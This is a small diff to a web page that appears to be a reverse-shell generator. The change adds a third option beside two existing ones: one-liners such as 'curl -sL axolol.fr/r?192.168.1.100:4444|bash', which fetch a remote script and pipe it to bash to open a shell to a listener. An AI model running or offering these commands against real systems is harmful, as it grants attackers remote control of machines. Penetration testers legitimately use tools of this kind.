@@ -54,6 +54,7 @@ draft: false
 </div>
 <p class="info">💡 Or use URL: <code>https://www.axolol.fr/rs/?192.168.1.100:4444</code></p>
 <p class="info">⚡ Or directly: <code>curl -sL axolol.fr/r|bash -s 192.168.1.100:4444</code></p>
+<p class="info">🔥 Or baked in: <code>curl -sL axolol.fr/r?192.168.1.100:4444|bash</code></p>
 </div>
 <div id="shells-container" style="display: none;">
 <div id="shells-output"></div>
